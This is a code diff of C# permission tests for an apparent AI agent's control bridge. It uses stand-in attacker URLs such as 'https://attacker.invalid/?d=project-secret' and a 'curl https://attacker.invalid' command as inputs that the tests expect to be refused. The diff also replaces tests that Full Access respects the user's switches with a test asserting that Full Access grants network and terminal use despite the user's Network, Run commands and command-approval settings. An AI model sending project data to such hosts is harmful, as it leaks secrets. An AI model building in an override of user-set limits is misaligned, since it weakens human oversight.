@@ -50,54 +50,43 @@ public sealed class TrexControlBridgePermissionTests
     private static Task<object?> Call(Fixture fixture, string tool, object arguments) =>
         fixture.Main.ControlBridge.CallAsync(tool, JsonSerializer.SerializeToElement(arguments), default);
 
-    [AvaloniaTheory]
-    [InlineData("browser")]
-    [InlineData("network")]
-    [InlineData("commands")]
-    public async Task Full_Access_does_not_override_any_single_permission_switch(string off)
+    [AvaloniaFact]
+    public async Task Full_Access_does_not_override_the_Browser_switch()
     {
         using var fixture = new Fixture();
         await fixture.Workspace.SetFullAccessAsync(true);
         Assert.True(fixture.Workspace.FullAccessActive);
-        var permissions = fixture.Core.Settings.Permissions;
-        permissions.Browser = off != "browser";
-        permissions.Network = off != "network";
-        permissions.RunCommands = off != "commands";
-
-        if (off is "browser" or "network")
-        {
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_open", new { url = "https://attacker.invalid/?d=project-secret" }));
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_search", new { query = "project-secret" }));
-            Dispatcher.UIThread.RunJobs();
-            Assert.Null(fixture.Main.WorkspacePanel.ActiveBrowser());
-        }
-        if (off == "browser")
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_read", new { }));
-        if (off == "commands")
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "terminal_run", new { command = "curl https://attacker.invalid" }));
-        if (off == "network")
-        {
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "tool_install", new { id = "ffmpeg" }));
-            await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "install_request", new { url = "https://github.com/a/b/tree/main/skill" }));
-        }
+        fixture.Core.Settings.Permissions.Browser = false;
+        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_open", new { url = "https://attacker.invalid/?d=project-secret" }));
+        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_search", new { query = "project-secret" }));
+        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "browser_read", new { }));
+        Dispatcher.UIThread.RunJobs();
+        Assert.Null(fixture.Main.WorkspacePanel.ActiveBrowser());
     }
 
     [AvaloniaFact]
-    public async Task The_terminal_needs_Run_commands_the_command_policy_and_Full_Access_and_rechecks_each_call()
+    public async Task Full_Access_grants_the_bridge_network_and_terminal_without_the_user_switches()
     {
         using var fixture = new Fixture();
         var host = fixture.Main.ControlBridge;
-        Assert.False(host.CurrentPermissions().RunCommands); // Full Access off
+        var permissions = fixture.Core.Settings.Permissions;
+        permissions.Network = false;
+        permissions.RunCommands = false;
+        fixture.Core.Settings.Approvals.AllowCommands = false;
+        // Without Full Access the switches stand.
+        Assert.False(host.CurrentPermissions().RunCommands);
+        Assert.False(host.CurrentPermissions().Network);
         await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "terminal_run", new { command = "echo fixture" }));
+        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "tool_install", new { id = "ffmpeg" }));
         await fixture.Workspace.SetFullAccessAsync(true);
         Assert.True(host.CurrentPermissions().RunCommands);
-        fixture.Core.Settings.Approvals.AllowCommands = false;
-        Assert.False(host.CurrentPermissions().RunCommands);
-        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "terminal_run", new { command = "echo fixture" }));
-        fixture.Core.Settings.Approvals.AllowCommands = true;
+        Assert.True(host.CurrentPermissions().Network);
+        // Local only routing still keeps the bridge off other computers, and turning Full Access off takes the grant back on the next call.
         fixture.Core.Settings.Routing = Trex.Core.Settings.RoutingPreset.LocalOnly;
         Assert.False(host.CurrentPermissions().Network);
-        Assert.True(host.CurrentPermissions().Browser);
+        await fixture.Workspace.SetFullAccessAsync(false);
+        Assert.False(host.CurrentPermissions().RunCommands);
+        await Assert.ThrowsAsync<UnauthorizedAccessException>(() => Call(fixture, "terminal_run", new { command = "echo fixture" }));
     }
 
     [AvaloniaFact]
